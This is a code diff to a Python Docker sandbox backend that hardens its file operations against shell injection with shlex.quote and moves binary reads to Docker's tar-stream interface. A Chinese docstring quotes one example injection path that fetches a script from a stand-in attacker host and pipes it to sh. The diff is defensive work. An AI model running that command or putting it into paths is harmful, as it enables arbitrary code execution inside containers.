@@ -6,6 +6,7 @@ Docker 沙箱后端
 import docker
 import base64
 import io
+import shlex
 import tarfile
 import json
 from typing import Optional
@@ -166,32 +167,65 @@ class CustomOpenSandbox(BaseSandbox):
 
     def read_file(self, path: str) -> str:
         """读取沙箱内文件内容（文本）"""
-        resp = self.execute(f"cat '{path}'")
+        resp = self.execute(f"cat {shlex.quote(path)}")
         if resp.exit_code != 0:
             raise FileNotFoundError(f"Cannot read file: {path} — {resp.output}")
         return resp.output
 
     def read_file_bytes(self, path: str) -> bytes:
-        """读取沙箱内文件内容（二进制，base64 传输）"""
-        resp = self.execute(f"base64 '{path}'")
-        if resp.exit_code != 0:
-            raise FileNotFoundError(f"Cannot read file: {path} — {resp.output}")
-        return base64.b64decode(resp.output.strip())
+        """读取沙箱内文件内容（二进制）。
+
+        这里**故意不走 shell**：以前是 `execute("base64 '<path>'")`，两个问题叠在一起 ——
+        1. 路径里的单引号能把 `'<path>'` 闭合掉，`'; curl attacker | sh; '` 这种形态会在
+           容器里执行任意命令（路径由模型给出，等同半可控输入）；
+        2. `execute()` 把输出截断在 100_000 字符，base64 的体积是原文的 4/3，
+           于是超过约 73KB 的文件读不出来。实测（74752B 起）截断点固定落在
+           `100000 - 换行数 = 98717` 个数据字符上，`b64decode` 因此稳定抛
+           `Invalid base64-encoded string: ... cannot be 1 more than a multiple of 4`
+           —— 是**响亮地失败**而不是静默坏文件，但结果一样：图表 PNG 正好在这个
+           尺寸附近，用户的下载请求直接报错。
+
+        `get_archive` 是 Docker 自己的 tar 流接口：没有 shell、没有 100_000 字符上限，
+        和写侧的 `put_archive` 对称。
+
+        注：`read_file`（文本）仍走 `cat`，那条路的 100_000 字符截断是**静默**的
+        （`ExecuteResponse.truncated` 置位但这里没检查）—— 属本轮未扩大的范围，
+        已记在 docs/AUTH_DESIGN.md 的遗留项里。
+        """
+        if self._container is None:
+            raise FileNotFoundError(f"沙箱未连接，无法读取: {path}")
+        try:
+            bits, _stat = self._container.get_archive(path)
+        except Exception as e:
+            raise FileNotFoundError(f"Cannot read file: {path} — {e}")
+        # get_archive 返回的是 tar 流；目录也会返回 tar，这里必须拒绝，
+        # 否则调用方会拿到 tar 里第一个不相干的文件。
+        raw = b"".join(bits)
+        with tarfile.open(fileobj=io.BytesIO(raw), mode="r:*") as tar:
+            members = [m for m in tar.getmembers() if m.isfile()]
+            if not members:
+                raise FileNotFoundError(f"不是普通文件（tar 内无文件成员）: {path}")
+            if len(members) > 1:
+                raise IsADirectoryError(f"路径对应一个目录而非单个文件: {path}")
+            handle = tar.extractfile(members[0])
+            if handle is None:
+                raise FileNotFoundError(f"Cannot read file: {path}")
+            return handle.read()
 
     def write_file(self, path: str, content: str | bytes) -> str:
         """写入内容到沙箱内文件（自动创建父目录）"""
         # 确保父目录存在
         dir_path = "/".join(path.rstrip("/").split("/")[:-1]) or "/"
-        self.execute(f"mkdir -p '{dir_path}'")
+        self.execute(f"mkdir -p {shlex.quote(dir_path)}")
 
+        # base64 载荷本身是 [A-Za-z0-9+/=]，不存在转义问题；需要引号的只有路径。
         if isinstance(content, str):
-            # 文本写入：base64 编码避免 shell 转义问题
             encoded = base64.b64encode(content.encode("utf-8")).decode("ascii")
-            resp = self.execute(f"echo '{encoded}' | base64 -d > '{path}'")
         else:
-            # 二进制写入
             encoded = base64.b64encode(content).decode("ascii")
-            resp = self.execute(f"echo '{encoded}' | base64 -d > '{path}'")
+        resp = self.execute(
+            f"echo {shlex.quote(encoded)} | base64 -d > {shlex.quote(path)}"
+        )
 
         if resp.exit_code != 0:
             raise IOError(f"Cannot write file: {path} — {resp.output}")
@@ -199,7 +233,7 @@ class CustomOpenSandbox(BaseSandbox):
 
     def list_dir(self, path: str = ".") -> list[str]:
         """列出沙箱内目录内容"""
-        resp = self.execute(f"ls -1 '{path}'")
+        resp = self.execute(f"ls -1 {shlex.quote(path)}")
         if resp.exit_code != 0:
             raise FileNotFoundError(f"Cannot list dir: {path} — {resp.output}")
         items = [line.strip() for line in resp.output.strip().split("\n") if line.strip()]
@@ -207,12 +241,12 @@ class CustomOpenSandbox(BaseSandbox):
 
     def file_exists(self, path: str) -> bool:
         """检查文件是否存在"""
-        resp = self.execute(f"test -e '{path}' && echo YES || echo NO")
+        resp = self.execute(f"test -e {shlex.quote(path)} && echo YES || echo NO")
         return "YES" in resp.output
 
     def is_directory(self, path: str) -> bool:
         """检查路径是否为目录"""
-        resp = self.execute(f"test -d '{path}' && echo YES || echo NO")
+        resp = self.execute(f"test -d {shlex.quote(path)} && echo YES || echo NO")
         return "YES" in resp.output
 
     def edit_file(self, path: str, old_text: str, new_text: str) -> str:
@@ -225,7 +259,10 @@ class CustomOpenSandbox(BaseSandbox):
 
     def glob(self, pattern: str, base_path: str = ".") -> list[str]:
         """文件模式匹配（支持递归）"""
-        resp = self.execute(f"find '{base_path}' -path '{pattern}' -type f 2>/dev/null | head -200")
+        resp = self.execute(
+            f"find {shlex.quote(base_path)} -path {shlex.quote(pattern)} "
+            f"-type f 2>/dev/null | head -200"
+        )
         if resp.exit_code != 0:
             return []
         return [line.strip() for line in resp.output.strip().split("\n") if line.strip()]
@@ -233,35 +270,37 @@ class CustomOpenSandbox(BaseSandbox):
     def grep(self, pattern: str, path: str = ".", recursive: bool = True) -> list[str]:
         """在文件中搜索文本模式"""
         flag = "-rn" if recursive else "-n"
-        resp = self.execute(f"grep {flag} '{pattern}' '{path}' 2>/dev/null | head -100")
+        resp = self.execute(
+            f"grep {flag} {shlex.quote(pattern)} {shlex.quote(path)} 2>/dev/null | head -100"
+        )
         if resp.exit_code != 0:
             return []
         return [line.strip() for line in resp.output.strip().split("\n") if line.strip()]
 
     def mkdir(self, path: str) -> str:
         """创建目录（含父目录）"""
-        resp = self.execute(f"mkdir -p '{path}'")
+        resp = self.execute(f"mkdir -p {shlex.quote(path)}")
         if resp.exit_code != 0:
             raise IOError(f"Cannot mkdir: {path} — {resp.output}")
         return f"OK: {path}"
 
     def rm(self, path: str) -> str:
         """删除文件或目录"""
-        resp = self.execute(f"rm -rf '{path}'")
+        resp = self.execute(f"rm -rf {shlex.quote(path)}")
         if resp.exit_code != 0:
             raise IOError(f"Cannot rm: {path} — {resp.output}")
         return f"OK: removed {path}"
 
     def cp(self, src: str, dst: str) -> str:
         """复制文件或目录"""
-        resp = self.execute(f"cp -r '{src}' '{dst}'")
+        resp = self.execute(f"cp -r {shlex.quote(src)} {shlex.quote(dst)}")
         if resp.exit_code != 0:
             raise IOError(f"Cannot cp: {src} -> {dst} — {resp.output}")
         return f"OK: {src} -> {dst}"
 
     def mv(self, src: str, dst: str) -> str:
         """移动文件或目录"""
-        resp = self.execute(f"mv '{src}' '{dst}'")
+        resp = self.execute(f"mv {shlex.quote(src)} {shlex.quote(dst)}")
         if resp.exit_code != 0:
             raise IOError(f"Cannot mv: {src} -> {dst} — {resp.output}")
         return f"OK: {src} -> {dst}"
@@ -282,7 +321,7 @@ class CustomOpenSandbox(BaseSandbox):
 
     def pip_install(self, package: str) -> str:
         """安装 Python 包"""
-        resp = self.execute(f"pip install {package} -q", timeout=120)
+        resp = self.execute(f"pip install {shlex.quote(package)} -q", timeout=120)
         if resp.exit_code != 0:
             return f"pip install failed: {resp.output}"
         return f"OK: installed {package}"
@@ -344,16 +383,13 @@ class CustomOpenSandbox(BaseSandbox):
     # ============================================================
 
     def download_files(self, paths: list[str]) -> list[FileDownloadResponse]:
-        """从容器中下载文件（base64 传输）"""
+        """从容器中下载文件（与 read_file_bytes 同一条 tar 流路径）"""
         results = []
         for path in paths:
             try:
-                resp = self.execute(f"base64 '{path}'")
-                if resp.exit_code == 0 and resp.output.strip():
-                    content = base64.b64decode(resp.output.strip())
-                    results.append(FileDownloadResponse(path=path, content=content, error=None))
-                else:
-                    results.append(FileDownloadResponse(path=path, content=None, error="file_not_found"))
+                results.append(
+                    FileDownloadResponse(path=path, content=self.read_file_bytes(path), error=None)
+                )
             except Exception as e:
                 results.append(FileDownloadResponse(path=path, content=None, error=str(e)))
         return results
@@ -403,7 +439,7 @@ class CustomOpenSandbox(BaseSandbox):
         tar_stream.seek(0)
 
         try:
-            self.execute(f"mkdir -p '{remote_dir}'")
+            self.execute(f"mkdir -p {shlex.quote(remote_dir)}")
             self._container.put_archive(remote_dir, tar_stream.read())
             return f"OK: uploaded {local_dir} -> {remote_dir}"
         except Exception as e:
